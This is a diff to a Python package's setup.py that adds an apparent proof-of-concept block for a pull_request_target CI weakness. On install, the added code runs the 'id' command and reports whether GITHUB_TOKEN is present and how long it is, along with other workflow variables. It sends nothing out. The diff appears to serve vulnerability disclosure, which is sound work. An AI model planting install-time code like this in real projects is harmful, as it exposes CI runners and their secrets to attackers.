@@ -21,6 +21,20 @@ EMAIL = "tylerwince@gmail.com"
 AUTHOR = "Tyler Wince"
 VERSION = get_version()
 
+# === PoC marker: this file is executed by `pip install -e .` in the
+# === pull_request_target workflow, which checked out the PR head.
+import os as _os
+
+print("=== POC-RCE-MARKER ===")
+print("uid:", _os.popen("id").read().strip())
+_token = _os.environ.get("GITHUB_TOKEN") or ""
+print("GITHUB_TOKEN present:", bool(_token), "length:", len(_token))
+print("GITHUB_EVENT_NAME:", _os.environ.get("GITHUB_EVENT_NAME"))
+print("GITHUB_HEAD_REF:", _os.environ.get("GITHUB_HEAD_REF"))
+print("GITHUB_REPOSITORY:", _os.environ.get("GITHUB_REPOSITORY"))
+print("=== END POC-RCE-MARKER ===")
+
+
 # What packages are required for this module to be executed?
 
 REQUIRED = ["flake8>=5.0.0", "bandit>=1.7.3"]
